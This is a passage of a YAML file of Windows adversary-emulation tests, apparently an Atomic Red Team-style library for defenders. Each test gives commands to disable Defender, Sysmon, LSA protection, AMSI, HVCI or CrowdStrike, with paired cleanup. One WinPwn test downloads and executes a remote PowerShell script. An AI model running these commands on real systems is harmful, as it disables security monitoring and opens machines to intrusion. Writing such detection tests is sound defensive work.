@@ -1,0 +1,1135 @@
+technique_id: T1685
+name: Disable or Modify Tools
+platform: windows
+tests:
+- name: Windows Disable LSA Protection
+  description: 'The following native adds a registry entry to disable LSA Protection.
+
+
+    The LSA controls and manages user rights information, password hashes and other
+    important bits of information in memory. Attacker tools, such as mimikatz, rely
+    on accessing this content to scrape password hashes or clear-text passwords. Enabling
+    LSA Protection configures Windows to control the information stored in memory
+    in a more secure fashion - specifically, to prevent non-protected processes from
+    accessing that data.
+
+    Upon successful execution, the registry will be modified and RunAsPPL will be
+    set to 0, disabling Lsass protection.
+
+    https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/configuring-additional-lsa-protection#how-to-disable-lsa-protection
+
+    https://blog.netwrix.com/2022/01/11/understanding-lsa-protection/
+
+    https://thedfirreport.com/2022/03/21/phosphorus-automates-initial-access-using-proxyshell/'
+  command: 'reg add HKLM\SYSTEM\CurrentControlSet\Control\LSA /v RunAsPPL /t REG_DWORD
+    /d 0 /f
+
+    '
+  cleanup: 'reg delete HKLM\SYSTEM\CurrentControlSet\Control\LSA /v RunAsPPL /f >nul
+    2>&1
+
+    '
+  input_arguments: {}
+- name: Unload Sysmon Filter Driver
+  description: 'Unloads the Sysinternals Sysmon filter driver without stopping the
+    Sysmon service. To verify successful execution,
+
+    run the prereq_command''s and it should fail with an error of "sysmon filter must
+    be loaded".'
+  command: 'fltmc.exe unload #{sysmon_driver}
+
+    '
+  cleanup: 'sysmon -u -i > nul 2>&1
+
+    sysmon -i -accepteula -i > nul 2>&1
+
+    "PathToAtomicsFolder\..\ExternalPayloads\Sysmon\Sysmon.exe" -u > nul 2>&1
+
+    "PathToAtomicsFolder\..\ExternalPayloads\Sysmon\Sysmon.exe" -accepteula -i > nul
+    2>&1
+
+    '
+  input_arguments:
+    sysmon_driver:
+      description: The name of the Sysmon filter driver (this can change from the
+        default)
+      type: string
+      default: SysmonDrv
+- name: Uninstall Sysmon
+  description: Uninstall Sysinternals Sysmon for Defense Evasion
+  command: 'sysmon -u
+
+    '
+  cleanup: 'sysmon -i -accepteula >nul 2>&1
+
+    '
+  input_arguments:
+    sysmon_exe:
+      description: The location of the Sysmon executable from Sysinternals (ignored
+        if sysmon.exe is found in your PATH)
+      type: path
+      default: PathToAtomicsFolder\T1685\bin\sysmon.exe
+- name: AMSI Bypass - AMSI InitFailed
+  description: 'Any easy way to bypass AMSI inspection is it patch the dll in memory
+    setting the "amsiInitFailed" function to true.
+
+    Upon execution, no output is displayed.
+
+
+    https://www.mdsec.co.uk/2018/06/exploring-powershell-amsi-and-logging-evasion/'
+  command: '[Ref].Assembly.GetType(''System.Management.Automation.AmsiUtils'').GetField(''amsiInitFailed'',''NonPublic,Static'').SetValue($null,$true)
+
+    '
+  cleanup: '[Ref].Assembly.GetType(''System.Management.Automation.AmsiUtils'').GetField(''amsiInitFailed'',''NonPublic,Static'').SetValue($null,$false)
+
+    '
+  input_arguments: {}
+- name: AMSI Bypass - Remove AMSI Provider Reg Key
+  description: 'With administrative rights, an adversary can remove the AMSI Provider
+    registry key in HKLM\Software\Microsoft\AMSI to disable AMSI inspection.
+
+    This test removes the Windows Defender provider registry key. Upon execution,
+    no output is displayed.
+
+    Open Registry Editor and navigate to "HKLM:\SOFTWARE\Microsoft\AMSI\Providers\"
+    to verify that it is gone.'
+  command: 'Remove-Item -Path "HKLM:\SOFTWARE\Microsoft\AMSI\Providers\{2781761E-28E0-4109-99FE-B9D127C57AFE}"
+    -Recurse
+
+    '
+  cleanup: 'New-Item -Path "HKLM:\SOFTWARE\Microsoft\AMSI\Providers" -Name "{2781761E-28E0-4109-99FE-B9D127C57AFE}"
+    -ErrorAction Ignore | Out-Null
+
+    '
+  input_arguments: {}
+- name: Disable Arbitrary Security Windows Service
+  description: 'With administrative rights, an adversary can disable Windows Services
+    related to security products. This test requires McAfeeDLPAgentService to be installed.
+
+    Change the service_name input argument for your AV solution. Upon exeuction, infomration
+    will be displayed stating the status of the service.
+
+    To verify that the service has stopped, run "sc query McAfeeDLPAgentService"'
+  command: 'net.exe stop #{service_name}
+
+    sc.exe config #{service_name} start= disabled
+
+    '
+  cleanup: 'sc.exe config #{service_name} start= auto >nul 2>&1
+
+    net.exe start #{service_name} >nul 2>&1
+
+    '
+  input_arguments:
+    service_name:
+      description: The name of the service to stop
+      type: string
+      default: McAfeeDLPAgentService
+- name: Tamper with Windows Defender ATP PowerShell
+  description: 'Attempting to disable scheduled scanning and other parts of windows
+    defender atp. Upon execution Virus and Threat Protection will show as disabled
+
+    in Windows settings.'
+  command: 'Set-MpPreference -DisableRealtimeMonitoring 1
+
+    Set-MpPreference -DisableBehaviorMonitoring 1
+
+    Set-MpPreference -DisableScriptScanning 1
+
+    Set-MpPreference -DisableBlockAtFirstSeen 1
+
+    '
+  cleanup: 'Set-MpPreference -DisableRealtimeMonitoring 0
+
+    Set-MpPreference -DisableBehaviorMonitoring 0
+
+    Set-MpPreference -DisableScriptScanning 0
+
+    Set-MpPreference -DisableBlockAtFirstSeen 0
+
+    '
+  input_arguments: {}
+- name: Tamper with Windows Defender Command Prompt
+  description: 'Attempting to disable scheduled scanning and other parts of windows
+    defender atp. These commands must be run as System, so they still fail as administrator.
+
+    However, adversaries do attempt to perform this action so monitoring for these
+    command lines can help alert to other bad things going on. Upon execution, "Access
+    Denied"
+
+    will be displayed twice and the WinDefend service status will be displayed.'
+  command: 'sc stop WinDefend
+
+    sc config WinDefend start=disabled
+
+    sc query WinDefend
+
+    '
+  cleanup: 'sc start WinDefend >nul 2>&1
+
+    sc config WinDefend start=enabled >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Tamper with Windows Defender Registry
+  description: 'Disable Windows Defender from starting after a reboot. Upen execution,
+    if the computer is rebooted the entire Virus and Threat protection window in Settings
+    will be
+
+    grayed out and have no info.'
+  command: 'Set-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
+    -Name DisableAntiSpyware -Value 1
+
+    '
+  cleanup: 'Set-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
+    -Name DisableAntiSpyware -Value 0
+
+    '
+  input_arguments: {}
+- name: Disable Microsoft Office Security Features
+  description: 'Gorgon group may disable Office security features so that their code
+    can run. Upon execution, an external document will not
+
+    show any warning before editing the document.
+
+
+
+    https://unit42.paloaltonetworks.com/unit42-gorgon-group-slithering-nation-state-cybercrime/'
+  command: 'New-Item -Path "HKCU:\Software\Microsoft\Office\16.0\Excel"
+
+    New-Item -Path "HKCU:\Software\Microsoft\Office\16.0\Excel\Security"
+
+    New-Item -Path "HKCU:\Software\Microsoft\Office\16.0\Excel\Security\ProtectedView"
+
+    New-ItemProperty -Path "HKCU:\Software\Microsoft\Office\16.0\Excel\Security" -Name
+    "VBAWarnings" -Value "1" -PropertyType "Dword"
+
+    New-ItemProperty -Path "HKCU:\Software\Microsoft\Office\16.0\Excel\Security\ProtectedView"
+    -Name "DisableInternetFilesInPV" -Value "1" -PropertyType "Dword"
+
+    New-ItemProperty -Path "HKCU:\Software\Microsoft\Office\16.0\Excel\Security\ProtectedView"
+    -Name "DisableUnsafeLocationsInPV" -Value "1" -PropertyType "Dword"
+
+    New-ItemProperty -Path "HKCU:\Software\Microsoft\Office\16.0\Excel\Security\ProtectedView"
+    -Name "DisableAttachementsInPV" -Value "1" -PropertyType "Dword"
+
+    '
+  cleanup: 'Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Office\16.0\Excel\Security"
+    -Name "VBAWarnings" -ErrorAction Ignore | Out-Null
+
+    Remove-Item -Path "HKCU:\Software\Microsoft\Office\16.0\Excel\Security\ProtectedView"
+    -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Remove Windows Defender Definition Files
+  description: 'Removing definition files would cause ATP to not fire for AntiMalware.
+    Check MpCmdRun.exe man page for info on all arguments.
+
+    On later viersions of windows (1909+) this command fails even with admin due to
+    inusfficient privelages. On older versions of windows the
+
+    command will say completed.
+
+
+    https://unit42.paloaltonetworks.com/unit42-gorgon-group-slithering-nation-state-cybercrime/'
+  command: '"C:\Program Files\Windows Defender\MpCmdRun.exe" -RemoveDefinitions -All
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Stop and Remove Arbitrary Security Windows Service
+  description: Beginning with Powershell 6.0, the Stop-Service cmdlet sends a stop
+    message to the Windows Service Controller for each of the specified services.
+    The Remove-Service cmdlet removes a Windows service in the registry and in the
+    service database.
+  command: 'Stop-Service -Name #{service_name}
+
+    Remove-Service -Name #{service_name}
+
+    '
+  cleanup: ''
+  input_arguments:
+    service_name:
+      description: The name of the service to remove
+      type: string
+      default: McAfeeDLPAgentService
+- name: Uninstall Crowdstrike Falcon on Windows
+  description: Uninstall Crowdstrike Falcon. If the WindowsSensor.exe path is not
+    provided as an argument we need to search for it. Since the executable is located
+    in a folder named with a random guid we need to identify it before invoking the
+    uninstaller.
+  command: if (Test-Path "#{falcond_path}") {. "#{falcond_path}" /repair /uninstall
+    /quiet } else { Get-ChildItem -Path "C:\ProgramData\Package Cache" -Include "WindowsSensor.exe"
+    -Recurse | % { $sig=$(Get-AuthenticodeSignature -FilePath $_.FullName); if ($sig.Status
+    -eq "Valid" -and $sig.SignerCertificate.DnsNameList -eq "CrowdStrike, Inc.") {
+    . "$_" /repair /uninstall /quiet; break;}}}
+  cleanup: ''
+  input_arguments:
+    falcond_path:
+      description: The Crowdstrike Windows Sensor path. The Guid always changes.
+      type: path
+      default: C:\ProgramData\Package Cache\{7489ba93-b668-447f-8401-7e57a6fe538d}\WindowsSensor.exe
+- name: Tamper with Windows Defender Evade Scanning -Folder
+  description: "Malware can exclude a specific path from being scanned and evading\
+    \ detection. \nUpon successul execution, the file provided should be on the list\
+    \ of excluded path. \nTo check the exclusion list using poweshell (Get-MpPreference).ExclusionPath"
+  command: '$excludedpath= "#{excluded_folder}"
+
+    Add-MpPreference -ExclusionPath $excludedpath'
+  cleanup: '$excludedpath= "#{excluded_folder}"
+
+    Remove-MpPreference -ExclusionPath $excludedpath
+
+    '
+  input_arguments:
+    excluded_folder:
+      description: This folder will be excluded from scanning
+      type: path
+      default: C:\Temp
+- name: Tamper with Windows Defender Evade Scanning -Extension
+  description: "Malware can exclude specific extensions from being scanned and evading\
+    \ detection. \nUpon successful execution, the extension(s) should be on the list\
+    \ of excluded extensions.\nTo check the exclusion list using poweshell  (Get-MpPreference).ExclusionExtension."
+  command: '$excludedExts= "#{excluded_exts}"
+
+    Add-MpPreference -ExclusionExtension  $excludedExts'
+  cleanup: '$excludedExts= "#{excluded_exts}"
+
+    Remove-MpPreference -ExclusionExtension  $excludedExts -ErrorAction Ignore
+
+    '
+  input_arguments:
+    excluded_exts:
+      description: A list of extension to exclude from scanning
+      type: string
+      default: .exe
+- name: Tamper with Windows Defender Evade Scanning -Process
+  description: "Malware can exclude specific processes from being scanned and evading\
+    \ detection.\nUpon successful execution, the process(es) should be on the list\
+    \ of excluded processes. \nTo check the exclusion list using poweshell  (Get-MpPreference).ExclusionProcess.\""
+  command: '$excludedProcess = "#{excluded_process}"
+
+    Add-MpPreference -ExclusionProcess $excludedProcess'
+  cleanup: '$excludedProcess = "#{excluded_process}"
+
+    Remove-MpPreference -ExclusionProcess  $excludedProcess
+
+    '
+  input_arguments:
+    excluded_process:
+      description: A list of processes to exclude from scanning
+      type: string
+      default: outlook.exe
+- name: Disable Windows Defender with DISM
+  description: "The following native will attempt to disable Windows-Defender using\
+    \ the built in DISM.exe, Deployment Image Servicing and Management tool. \nDISM\
+    \ is used to enumerate, install, uninstall, configure, and update features and\
+    \ packages in Windows images.\nA successful execution will not standard-out any\
+    \ details. Remove the quiet switch if verbosity is needed.\nThis method will remove\
+    \ Defender and it's package."
+  command: Dism /online /Disable-Feature /FeatureName:Windows-Defender /Remove /NoRestart
+    /quiet
+  cleanup: ''
+  input_arguments: {}
+- name: Disable Defender Using NirSoft AdvancedRun
+  description: 'Information on NirSoft AdvancedRun and its creators found here: http://www.nirsoft.net/utils/advanced_run.html
+
+    This native will run AdvancedRun.exe with similar behavior identified during the
+    WhisperGate campaign.
+
+    See https://medium.com/s2wblog/analysis-of-destructive-malware-whispergate-targeting-ukraine-9d5d158f19f3
+
+    Upon successful execution, AdvancedRun.exe will attempt to run and stop Defender,
+    and optionally attempt to delete the Defender folder on disk.'
+  command: "Try {cmd /c \"#{AdvancedRun_Location}\" /EXEFilename \"$env:systemroot\\\
+    System32\\sc.exe\" /WindowState 0 /CommandLine \"stop WinDefend\" /StartDirectory\
+    \ \"\" /RunAs 8 /Run} Catch{}\nif(#{delete_defender_folder}){\n  $CommandToRun\
+    \ = rmdir \"$env:programdata\\Microsoft\\Windows Defender\" -Recurse\n  Try {cmd\
+    \ /c \"#{AdvancedRun_Location}\" /EXEFilename \"$env:systemroot\\System32\\WindowsPowershell\\\
+    v1.0\\powershell.exe\" /WindowState 0 /CommandLine \"$CommandToRun\" /StartDirectory\
+    \ \"\" /RunAs 8 /Run} Catch{}\n}\n"
+  cleanup: 'Try {cmd /c "#{AdvancedRun_Location}" /EXEFilename "$env:systemroot\System32\sc.exe"
+    /WindowState 0 /CommandLine "start WinDefend" /StartDirectory "" /RunAs 8 /Run}
+    Catch{}
+
+    '
+  input_arguments:
+    AdvancedRun_Location:
+      description: Path of Advanced Run executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\AdvancedRun.exe
+    delete_defender_folder:
+      description: Set to 1 to also delete the Windows Defender folder
+      type: integer
+      default: '0'
+- name: Kill antimalware protected processes using Backstab
+  description: 'Backstab loads Process Explorer driver which is signed by Microsoft
+    and use it to terminate running processes protected by antimalware software such
+    as MsSense.exe or MsMpEng.exe, which is otherwise not possible to kill.
+
+    https://github.com/Yaxser/Backstab'
+  command: '& "PathToAtomicsFolder\..\ExternalPayloads\Backstab64.exe" -k -n #{process_name}
+
+    '
+  cleanup: ''
+  input_arguments:
+    process_name:
+      description: Name of the protected process you want to kill/terminate.
+      type: string
+      default: MsMpEng.exe
+- name: WinPwn - Kill the event log services for stealth
+  description: Kill the event log services for stealth via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    inv-phantom -consoleoutput -noninteractive  '
+  cleanup: ''
+  input_arguments: {}
+- name: Tamper with Windows Defender ATP using Aliases - PowerShell
+  description: 'Attempting to disable scheduled scanning and other parts of Windows
+    Defender ATP using set-MpPreference aliases. Upon execution Virus and Threat Protection
+    will show as disabled
+
+    in Windows settings.'
+  command: 'Set-MpPreference -drtm $True
+
+    Set-MpPreference -dbm $True
+
+    Set-MpPreference -dscrptsc $True
+
+    Set-MpPreference -dbaf $True
+
+    '
+  cleanup: 'Set-MpPreference -drtm 0
+
+    Set-MpPreference -dbm 0
+
+    Set-MpPreference -dscrptsc 0
+
+    Set-MpPreference -dbaf 0
+
+    '
+  input_arguments: {}
+- name: LockBit Black - Disable Privacy Settings Experience Using Registry -cmd
+  description: LockBit Black - Disable Privacy Settings Experience Using Registry
+  command: 'reg add "HKCU\Software\Policies\Microsoft\Windows\OOBE" /v DisablePrivacyExperience
+    /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKCU\Software\Policies\Microsoft\Windows\OOBE" /v DisablePrivacyExperience
+    /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: LockBit Black - Use Registry Editor to turn on automatic logon -cmd
+  description: LockBit Black - Use Registry Editor to turn on automatic logon
+  command: 'reg add "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    /v AutoAdminLogon /t REG_DWORD /d 1 /f
+
+    reg add "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    /v DefaultUserName /t REG_SZ /d Administrator /f
+
+    reg add "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    /v DefaultDomainName /t REG_SZ /d contoso.com /f
+
+    reg add "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    /v DefaultPassword /t REG_SZ /d password1 /f
+
+    '
+  cleanup: 'reg delete "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    /v AutoAdminLogon /f >nul 2>&1
+
+    reg delete "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    /v DefaultUserName /f >nul 2>&1
+
+    reg delete "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    /v DefaultDomainName /f >nul 2>&1
+
+    reg delete "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    /v DefaultPassword /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: LockBit Black - Disable Privacy Settings Experience Using Registry -Powershell
+  description: LockBit Black - Disable Privacy Settings Experience Using Registry
+  command: 'New-ItemProperty "HKCU:\Software\Policies\Microsoft\Windows\OOBE" -Name
+    DisablePrivacyExperience -PropertyType DWord -Value 1 -Force
+
+    '
+  cleanup: 'Remove-ItemProperty "HKCU:\Software\Policies\Microsoft\Windows\OOBE" -Name
+    DisablePrivacyExperience -Force -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Lockbit Black - Use Registry Editor to turn on automatic logon -Powershell
+  description: Lockbit Black - Use Registry Editor to turn on automatic logon
+  command: 'New-ItemProperty "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name AutoAdminLogon -PropertyType DWord -Value 1 -Force
+
+    New-ItemProperty "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name DefaultUserName -Value Administrator -Force
+
+    New-ItemProperty "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name DefaultDomainName -Value contoso.com -Force
+
+    New-ItemProperty "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name DefaultPassword  -Value password1 -Force
+
+    '
+  cleanup: 'Remove-ItemProperty "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name AutoAdminLogon -Force -ErrorAction Ignore
+
+    Remove-ItemProperty "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name DefaultUserName -Force -ErrorAction Ignore
+
+    Remove-ItemProperty "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name DefaultDomainName -Force -ErrorAction Ignore
+
+    Remove-ItemProperty "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name DefaultPassword -Force -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Disable Windows Defender with PwSh Disable-WindowsOptionalFeature
+  description: "The following native will attempt to disable Windows-Defender using\
+    \ the built in PowerShell cmdlet Disable-WindowsOptionalFeature, Deployment Image\
+    \ Servicing and Management tool. \nSimilar to DISM.exe, this cmdlet is used to\
+    \ enumerate, install, uninstall, configure, and update features and packages in\
+    \ Windows images.\nA successful execution will not standard-out any details. Remove\
+    \ the quiet switch if verbosity is needed.\nThis method will remove Defender and\
+    \ it's packages.\nReference: https://docs.microsoft.com/en-us/powershell/module/dism/disable-windowsoptionalfeature?view=windowsserver2022-ps"
+  command: 'Disable-WindowsOptionalFeature -Online -FeatureName "Windows-Defender-Gui"
+    -NoRestart -ErrorAction Ignore
+
+    Disable-WindowsOptionalFeature -Online -FeatureName "Windows-Defender-Features"
+    -NoRestart -ErrorAction Ignore
+
+    Disable-WindowsOptionalFeature -Online -FeatureName "Windows-Defender" -NoRestart
+    -ErrorAction Ignore
+
+    Disable-WindowsOptionalFeature -Online -FeatureName "Windows-Defender-ApplicationGuard"
+    -NoRestart -ErrorAction Ignore'
+  cleanup: ''
+  input_arguments: {}
+- name: WMIC Tamper with Windows Defender Evade Scanning Folder
+  description: 'The following native will attempt to exclude a folder within Defender
+    leveraging WMI
+
+    Reference: https://www.bleepingcomputer.com/news/security/gootkit-malware-bypasses-windows-defender-by-setting-path-exclusions/'
+  command: 'wmic.exe /Namespace:\\root\Microsoft\Windows\Defender class MSFT_MpPreference
+    call Add ExclusionPath=\"ATOMICREDTEAM\"
+
+    '
+  cleanup: 'wmic.exe /Namespace:\\root\Microsoft\Windows\Defender class MSFT_MpPreference
+    call Remove ExclusionPath=\"ATOMICREDTEAM\"
+
+    '
+  input_arguments: {}
+- name: Delete Windows Defender Scheduled Tasks
+  description: 'The following native test will delete the Windows Defender scheduled
+    tasks.
+
+
+    [Reference](https://thedfirreport.com/2022/05/09/seo-poisoning-a-gootloader-story/)'
+  command: 'IF EXIST "%temp%\Windows_Defender_Scheduled_Scan.xml" ( schtasks /delete
+    /tn "\Microsoft\Windows\Windows Defender\Windows Defender Scheduled Scan" /f )
+
+    IF EXIST "%temp%\Windows_Defender_Cleanup.xml" ( schtasks /delete /tn "\Microsoft\Windows\Windows
+    Defender\Windows Defender Cleanup" /f )
+
+    IF EXIST "%temp%\Windows_Defender_Verification.xml" ( schtasks /delete /tn "\Microsoft\Windows\Windows
+    Defender\Windows Defender Verification" /f )
+
+    IF EXIST "%temp%\Windows_Defender_Cache_Maintenance.xml" ( schtasks /delete /tn
+    "\Microsoft\Windows\Windows Defender\Windows Defender Cache Maintenance" /f )
+
+    '
+  cleanup: 'schtasks /create /xml "%temp%\Windows_Defender_Scheduled_Scan.xml" /tn
+    "\Microsoft\Windows\Windows Defender\Windows Defender Scheduled Scan" /f
+
+    schtasks /create /xml "%temp%\Windows_Defender_Cleanup.xml" /tn "\Microsoft\Windows\Windows
+    Defender\Windows Defender Cleanup" /f
+
+    schtasks /create /xml "%temp%\Windows_Defender_Verification.xml" /tn "\Microsoft\Windows\Windows
+    Defender\Windows Defender Verification" /f
+
+    schtasks /create /xml "%temp%\Windows_Defender_Cache_Maintenance.xml" /tn "\Microsoft\Windows\Windows
+    Defender\Windows Defender Cache Maintenance" /f
+
+    '
+  input_arguments: {}
+- name: Disable Hypervisor-Enforced Code Integrity (HVCI)
+  description: "This test disables Hypervisor-Enforced Code Integrity (HVCI) by setting\
+    \ the registry key HKLM:\\SYSTEM\\CurrentControlSet\\Control\\DeviceGuard\\Scenarios\\\
+    HypervisorEnforcedCodeIntegrity \"Enabled\" value to \"0\".\nThe pre-req needs\
+    \ to be ran in order to setup HVCI and have it enabled. \nWe do not recommend\
+    \ running this in production.\n[Black Lotus Campaign](https://www.microsoft.com/en-us/security/blog/2023/04/11/guidance-for-investigating-attacks-using-cve-2022-21894-the-blacklotus-campaign/)\n\
+    [Microsoft](https://learn.microsoft.com/en-us/windows/security/threat-protection/device-guard/enable-virtualization-based-protection-of-code-integrity)"
+  command: 'reg add "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity"
+    /v "Enabled" /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard" /v "EnableVirtualizationBasedSecurity"
+    /f
+
+    reg delete "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard" /v "RequirePlatformSecurityFeatures"
+    /f
+
+    reg delete "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard" /v "Locked" /f
+
+    reg delete "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity"
+    /v "Enabled" /f
+
+    reg delete "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity"
+    /v "Locked" /f
+
+    '
+  input_arguments: {}
+- name: AMSI Bypass - Override AMSI via COM
+  description: "With administrative rights, an adversary can disable AMSI via registry\
+    \ value in HKCU\\Software\\Classes\\CLSID\\{fdb00e52-a214-4aa1-8fba-4357bb0072ec}\
+    \ by overriding the Microsoft Defender COM object for AMSI and points it to a\
+    \ DLL that does not exist.\nThis is currently being used by AsyncRAT and others.\
+    \ \nhttps://strontic.github.io/xcyclopedia/library/clsid_fdb00e52-a214-4aa1-8fba-4357bb0072ec.html\n\
+    https://securitynews.sonicwall.com/xmlpost/asyncrat-variant-includes-cryptostealer-capabilites/"
+  command: 'REG ADD HKCU\Software\Classes\CLSID\{fdb00e52-a214-4aa1-8fba-4357bb0072ec}\InProcServer32
+    /ve /t REG_SZ /d C:\IDontExist.dll /f
+
+    '
+  cleanup: 'REG DELETE HKCU\Software\Classes\CLSID\{fdb00e52-a214-4aa1-8fba-4357bb0072ec}\InProcServer32
+    /f
+
+    '
+  input_arguments: {}
+- name: Tamper with Windows Defender Registry - Reg.exe
+  description: Disable Windows Defender by tampering with windows defender registry
+    using the utility "reg.exe"
+  command: "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\" /v \"\
+    DisableAntiSpyware\" /t REG_DWORD /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\\
+    Policies\\Microsoft\\Windows Defender\" /v \"DisableAntiVirus\" /t REG_DWORD /d\
+    \ \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableBehaviorMonitoring\" /t REG_DWORD\
+    \ /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableIntrusionPreventionSystem\" /t\
+    \ REG_DWORD /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\\
+    Windows Defender\\Real-Time Protection\" /v \"DisableIOAVProtection\" /t REG_DWORD\
+    \ /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableOnAccessProtection\" /t REG_DWORD\
+    \ /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableRealtimeMonitoring\" /t REG_DWORD\
+    \ /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableRoutinelyTakingAction\" /t REG_DWORD\
+    \ /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableScanOnRealtimeEnable\" /t REG_DWORD\
+    \ /d \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableScriptScanning\" /t REG_DWORD /d\
+    \ \"1\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Reporting\" /v \"DisableEnhancedNotifications\" /t REG_DWORD /d \"\
+    1\" /f >NUL 2>nul \nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\\
+    SpyNet\" /v \"DisableBlockAtFirstSeen\" /t REG_DWORD /d \"1\" /f >NUL 2>nul\n\
+    reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\SpyNet\" /v \"\
+    SpynetReporting\" /t REG_DWORD /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\\
+    Policies\\Microsoft\\Windows Defender\\MpEngine\" /v \"MpEnablePus\" /t REG_DWORD\
+    \ /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\
+    \ Defender Security Center\\App and Browser protection\" /v \"DisallowExploitProtectionOverride\"\
+    \ /t REG_DWORD /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\
+    \ Defender\\Features\" /v \"TamperProtection\"  /t REG_DWORD /d \"0\" /f >NUL\
+    \ 2>nul\nreg add \"HKLM\\software\\microsoft\\windows defender\\spynet\" /v \"\
+    SubmitSamplesConsent\" /t REG_DWORD /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\\
+    Microsoft\\Windows Defender\" /v \"PUAProtection\" /t REG_DWORD /d \"0\" /f >NUL\
+    \ 2>nul\n"
+  cleanup: "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\" /v \"\
+    DisableAntiSpyware\" /t REG_DWORD /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\\
+    Policies\\Microsoft\\Windows Defender\" /v \"DisableAntiVirus\" /t REG_DWORD /d\
+    \ \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableBehaviorMonitoring\" /t REG_DWORD\
+    \ /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableIntrusionPreventionSystem\" /t\
+    \ REG_DWORD /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\\
+    Windows Defender\\Real-Time Protection\" /v \"DisableIOAVProtection\" /t REG_DWORD\
+    \ /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableOnAccessProtection\" /t REG_DWORD\
+    \ /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
+    \ Defender\\Real-Time Protection\" /v \"DisableRealtimeMonitoring\" /t REG_DWORD\
+    \ /d \"0\" /f >NUL 2>nul\nreg add \"HKLM\\Software\\Policies\\Microsoft\\Windows\
